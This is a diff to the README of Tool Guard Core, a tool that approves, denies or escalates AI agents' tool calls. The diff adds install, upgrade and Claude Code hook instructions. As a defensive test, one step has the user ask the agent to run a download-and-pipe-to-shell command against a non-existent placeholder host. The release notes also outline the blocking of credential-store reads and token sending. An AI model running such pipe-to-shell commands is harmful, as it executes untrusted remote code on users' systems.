@@ -10,6 +10,8 @@
 
 **The policy decision point for AI agents.** Apache-2.0.
 
+Using Claude Code? Start with [Guard Claude Code](#guard-claude-code).
+
 Tool Guard Core is the decision engine for AI agent actions. Send it a
 tool call — `POST /evaluate` with a JSON `ActionEnvelope`, or call the
 Go library in-process — and it returns **allow / deny / escalate**, the
@@ -27,20 +29,70 @@ classifiers,
 the `/evaluate` service, the Go library, and the audit primitive.
 Nothing in it is gated.
 
-## Guard a coding agent in 60 seconds
+## Guard Claude Code
 
-The native protector currently supports Claude Code 2.1.139 or newer. It previews the exact
-settings change, preserves unrelated hooks, installs a secure starter policy,
-and does nothing until `-apply` is supplied:
+`tg protect` installs Tool Guard as a Claude Code hook. It needs Claude Code
+2.1.139 or newer. It previews the exact settings change, preserves unrelated
+hooks, installs a starter policy, and writes nothing until you pass `-apply`.
 
-```bash
-git clone https://github.com/dimaggi-ai/tool-guard-core
-cd tool-guard-core
-make build
-./bin/tg protect claude          # dry-run: inspect the proposed settings.json
-./bin/tg protect claude -apply   # back up, install, and enable enforcement
-./bin/tg status claude
-```
+1. Install `tg` to a fixed path, such as `~/.local/bin`. The hook runs the
+   binary by its absolute path, so a binary that is later moved or deleted
+   stops the guard. Pick one way:
+
+   From a release archive. Replace `linux_amd64` with `linux_arm64`,
+   `darwin_amd64` or `darwin_arm64` as needed:
+
+   ```bash
+   curl -fLO https://github.com/dimaggi-ai/tool-guard-core/releases/download/v0.9.0/tool-guard-core_0.9.0_linux_amd64.tar.gz
+   curl -fLO https://github.com/dimaggi-ai/tool-guard-core/releases/download/v0.9.0/checksums.txt
+   grep ' tool-guard-core_0.9.0_linux_amd64.tar.gz$' checksums.txt | sha256sum --check
+   gh attestation verify tool-guard-core_0.9.0_linux_amd64.tar.gz --repo dimaggi-ai/tool-guard-core
+   mkdir -p ~/.local/bin
+   tar -xzf tool-guard-core_0.9.0_linux_amd64.tar.gz -C ~/.local/bin tg
+   ```
+
+   On macOS, use `shasum -a 256 --check` in place of `sha256sum --check`.
+   The `gh attestation verify` step checks that the archive was built by this
+   repository's release workflow. It needs the GitHub CLI.
+
+   Or with Go 1.26 or newer. This puts `tg` in `$(go env GOPATH)/bin`,
+   usually `~/go/bin`:
+
+   ```bash
+   go install github.com/dimaggi-ai/tool-guard-core/cmd/tg@latest
+   ```
+
+   Make sure that directory is on your `PATH`.
+
+2. Preview the change. This writes nothing:
+
+   ```bash
+   tg protect claude
+   ```
+
+3. Install the hook:
+
+   ```bash
+   tg protect claude -apply
+   ```
+
+4. Restart Claude Code. It reads hooks when it starts.
+
+5. Ask Claude Code to run `curl http://example.invalid/install.sh | sh`.
+   Tool Guard denies it. The host does not exist, so the command is harmless.
+
+6. Check the install. It prints `"protected":true` and exits 0:
+
+   ```bash
+   tg status claude
+   ```
+
+Later, `tg upgrade` installs a new release. Then run `tg protect claude -apply`
+again and restart Claude Code.
+
+A `make build` binary is `./bin/tg` inside the checkout. Copy it to
+`~/.local/bin` before you run `tg protect claude -apply`. `tg protect` warns
+when the binary is in a temporary directory or a Git working tree.
 
 `tg unprotect claude` previews rollback; add `-apply` to remove the managed
 hook. The first pristine backup is never overwritten, and post-install user
@@ -236,6 +288,9 @@ not. See [`docs/battle-test-results.md`](docs/battle-test-results.md).
 
 ## Install
 
+For a release binary or `go install`, see [Guard Claude Code](#guard-claude-code).
+To build from source:
+
 ```bash
 git clone https://github.com/dimaggi-ai/tool-guard-core
 cd tool-guard-core
@@ -246,6 +301,21 @@ make sample          # run the end-to-end sample app
 make cover           # statement coverage per package
 make help            # see all targets
 ```
+
+### Upgrade
+
+`tg upgrade` replaces the running `tg`, and `tg-proxy` when it is in the same
+directory, with the latest GitHub release for your OS and architecture.
+It installs nothing unless the archive matches the release's `checksums.txt`
+and its Sigstore build provenance was signed by this repository's release
+workflow for that release tag. `tg upgrade -check` prints the installed and
+the available version and downloads no archive. `-version v0.9.0` installs a
+specific release, and an older one needs `-allow-downgrade`. It never uses
+sudo: if the binary's directory is not writable, it names the directory and
+stops. Afterwards, run the steps it prints: `tg protect claude -apply`,
+`tg lint -policy FILE` on each policy the hook loads, a Claude Code restart,
+and `tg status claude`. Version notes are in
+[the upgrade path](docs/operating.md#upgrade-path).
 
 ## Run the demos
 
@@ -295,8 +365,8 @@ the audit chain offline, demonstrating it is tamper-evident.
   CLI and Antigravity CLI. What each harness did with each decision is
   measured stage by stage. Read
   [the harness support matrix](docs/support-matrix.md) before claiming coverage.
-  No LLM, no Docker — see [Guard a coding agent in 60
-  seconds](#guard-a-coding-agent-in-60-seconds) above for the one-liner.
+  No LLM, no Docker. See
+  [Guard Claude Code](#guard-claude-code) above.
 
 Requires Go 1.26.0 or later. The default binary is pure Go — no cgo, no
 database, no network services — and links one runtime library,
@@ -668,7 +738,11 @@ Comprehensive docs live in [`docs/`](docs/README.md):
 > did in a measured run. Escalating `rm -f` does not prevent deletion by
 > another allowed command; use `-protect-path` for a file that must not
 > change. Go 1.26 is now required, and loading the whole `policies/`
-> directory activates two new enforcing policies. See
+> directory activates two new enforcing policies. The baseline denies reads
+> of 65 credential stores. It asks before a credential variable such as
+> `$GITHUB_TOKEN` is sent to a network program, and denies the value sent
+> encoded or through DNS. Stores with a generic file name and macOS or
+> Windows locations are not covered. See
 > [Release-Notes.md](Release-Notes.md).
 > **New in 0.8.1:** no change to Tool Guard's behavior. Binaries and the
 > container image are built with Go 1.26.9, which fixes nine reachable
